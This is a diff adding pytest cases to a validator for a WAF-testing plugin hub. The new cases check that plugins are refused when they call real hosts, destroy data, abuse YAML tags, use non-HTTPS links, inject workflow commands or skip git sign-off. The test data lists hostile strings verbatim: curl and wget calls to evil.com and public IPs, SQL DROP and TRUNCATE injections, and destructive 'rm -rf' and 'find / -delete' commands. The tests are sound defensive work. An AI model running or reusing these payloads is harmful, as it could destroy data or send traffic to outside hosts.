@@ -163,6 +163,26 @@ def test_names_are_unique_across_the_hub_and_wafmap(tmp_path, capsys):
     ("<script src=/x.js></script>", False),
     ("http://wafmap.invalid/p.dtd", False),
     ("; nslookup wafmap.invalid", False),
+    # From the M4 audit's independent review
+    ("; curl 8.8.8.8/x", True),
+    ("| wget 134744072", True),
+    ("; curl [2606:4700:4700::1111]", True),
+    ("http://a@b@8.8.8.8/latest", True),
+    ("; nslookup d4t4.ev1l.xn--p1ai", True),
+    ("http:8.8.8.8/", True),
+    ("http:evil.com", True),
+    ("<img alt=xmlns='x src=http://evil.com/a.png '>", True),
+    ("'; DROP/**/TABLE users;--", True),
+    ("'; TRUNCATE users;--", True),
+    ("x; rm --recursive --force /var/www", True),
+    ("x; find / -delete", True),
+    ("'; DELETE/**/FROM users;--", True),
+    ("x; Remove-Item -Recurse C:\\x", True),
+    ("1%27%3B%20DROP%20TABLE%20users", True),
+    ("; ping -c 1 127.0.0.1", False),
+    ("; dig +short wafmap.invalid", False),
+    ("fetch('//evil.com')", True),
+    ("<svg xmlns=\"http://www.w3.org/2000/svg\" onload=alert(1)>", False),
 ])
 def test_payloads_must_not_reach_real_hosts_or_destroy(tmp_path, payload, bad):
     text = plugin().replace('"<script>x</script>"', json.dumps(payload))
@@ -229,6 +249,44 @@ def test_validator_errors_are_reported(tmp_path):
     assert report.errors >= 1
 
 
+@pytest.mark.parametrize("field, value", [
+    ("cookies", {"x; curl http://evil.com/ && rm -rf / #": "1"}),
+    ("multipart", {"fields": {"http://evil.com/; DROP TABLE users": "{payload}"}}),
+    ("headers", {"X-Test": 8.8}),
+])
+def test_keys_and_non_string_values_are_checked(tmp_path, field, value):
+    text = plugin() + "request: " + json.dumps({field: value}) + "\n"
+    root = repo(tmp_path, {"plugins/alice/sample-plugin.yaml": text})
+    report = run_check(root)
+    assert (report.errors > 0) is (field != "headers")
+
+
+@pytest.mark.parametrize("extra, message", [
+    ("x: &a [1, 2]\ny: *a", "anchors or aliases"),
+    ("x: !!binary aGk=", "YAML tag"),
+    ("x: !!set {a, b}", "YAML tag"),
+    ("x: 2024-01-01", "date"),
+])
+def test_yaml_tricks_are_refused(tmp_path, capsys, extra, message):
+    root = repo(tmp_path, {"plugins/alice/sample-plugin.yaml": plugin() + extra + "\n"})
+    assert run_check(root).errors >= 1
+    assert message in capsys.readouterr().out
+
+
+def test_references_must_be_https(tmp_path, capsys):
+    text = plugin().replace('["https://owasp.org/x"]', '["http://owasp.org/x", "javascript:alert(1)"]')
+    root = repo(tmp_path, {"plugins/alice/sample-plugin.yaml": text})
+    assert run_check(root).errors == 2
+
+
+def test_annotations_cannot_inject_workflow_commands(capsys):
+    report = check.Report()
+    report.actions = True
+    report.error("plugins/alice/x\n::add-mask::y,z:w.yaml", "bad\n::notice::forged")
+    out = capsys.readouterr().out
+    assert out.count("\n") == 1 and out.startswith("::error file=plugins/alice/x%0A%3A%3Aadd-mask%3A%3Ay%2Cz%3Aw.yaml::")
+
+
 def git(root, *args):
     subprocess.run(["git", *args], cwd=root, check=True, capture_output=True)
 
@@ -264,6 +322,75 @@ def test_signoff_is_required(history):
     report = check.Report()
     check.check_signoffs(history, base, head(history), report)
     assert report.errors == 0
+
+
+def test_merge_commits_need_no_signoff(history):
+    base = head(history)
+    repo(history, {"plugins/alice/sample-plugin.yaml": plugin()})
+    git(history, "add", "-A")
+    git(history, "commit", "-q", "-s", "-m", "Add plugin")
+    git(history, "checkout", "-q", "main")
+    repo(history, {"README.md": "changed on main\n"})
+    git(history, "add", "-A")
+    git(history, "commit", "-q", "-s", "-m", "Maintainer change")
+    main_tip = head(history)
+    git(history, "checkout", "-q", "pr")
+    git(history, "merge", "-q", "--no-edit", "main")  # what GitHub's "Update branch" makes
+    report = check.Report()
+    check.check_signoffs(history, main_tip, head(history), report)
+    assert report.errors == 0
+    changes = check.Report()
+    check.check_changes(history, main_tip, head(history), "alice", changes)
+    assert changes.errors == 0
+
+
+def test_a_hand_made_merge_still_needs_signoff(history):
+    """A merge commit whose content isn't git's own merge result carries new work: it needs a sign-off."""
+    base = head(history)
+    git(history, "commit", "-q", "--allow-empty", "-s", "-m", "Signed, empty")
+    signed = head(history)
+    repo(history, {"plugins/alice/sample-plugin.yaml": plugin()})
+    git(history, "add", "-A")
+    tree = subprocess.run(["git", "write-tree"], cwd=history, capture_output=True, text=True).stdout.strip()
+    sha = subprocess.run(["git", "commit-tree", tree, "-p", signed, "-p", base, "-m", "Merge"], cwd=history,
+                         capture_output=True, text=True, check=True).stdout.strip()
+    report = check.Report()
+    report.actions = False
+    check.check_signoffs(history, base, sha, report)
+    assert report.errors == 1
+
+
+def test_signoff_check_survives_control_characters(history):
+    base = head(history)
+    git(history, "commit", "-q", "--allow-empty", "-s", "-m", "Odd \x1e\x1f message")
+    report = check.Report()
+    report.actions = False
+    check.check_signoffs(history, base, head(history), report)
+    assert report.errors == 0
+
+
+def test_submodules_and_links_are_refused(history, capsys):
+    base = head(history)
+    git(history, "update-index", "--add", "--cacheinfo", f"160000,{base},plugins/alice/payloads")
+    git(history, "commit", "-q", "-s", "-m", "Add a submodule")
+    report = check.Report()
+    report.actions = False
+    check.check_changes(history, base, head(history), "alice", report)
+    assert report.errors == 1 and "submodules" in capsys.readouterr().out
+
+
+def test_dependabot_may_only_bump_dependencies(history):
+    base = head(history)
+    repo(history, {"requirements.txt": "wafmap==9.9.9\n", "scripts/check.py": "# changed\n"})
+    git(history, "add", "-A")
+    git(history, "commit", "-q", "-m", "Bump wafmap")
+    report = check.Report()
+    report.actions = False
+    check.check_changes(history, base, head(history), "dependabot[bot]", report)
+    assert report.errors == 1  # scripts/check.py, not requirements.txt
+    signoffs = check.Report()
+    check.check_signoffs(history, base, head(history), signoffs, "dependabot[bot]")
+    assert signoffs.errors == 0
 
 
 def test_signoff_must_match_the_author(history):
